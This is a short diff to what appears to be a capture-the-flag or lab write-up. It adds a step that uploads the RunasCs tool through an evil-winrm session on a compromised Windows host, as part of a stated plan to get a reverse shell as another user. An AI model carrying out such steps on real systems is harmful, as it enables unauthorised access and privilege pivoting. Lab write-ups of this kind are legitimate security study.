@@ -762,6 +762,15 @@ So the plan is to use runascs to get a reverse shell as `c.sanches` from my evil
 https://github.com/antonioCoco/RunasCs
 
 ```python
+evil-winrm-py PS C:\ProgramData> upload RunasCs.exe .
+Uploading /home/kali/hsm/gearvault/RunasCs.exe: 100%|█████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████| 50.5k/50.5k [00:04<00:00, 12.6kB/s]
+[+] File uploaded successfully as: C:\ProgramData\RunasCs.exe
+evil-winrm-py PS C:\ProgramData>
+```
+
+Ill upload it using my `m.kelly` session
+
+```pythom
 
 ```
 
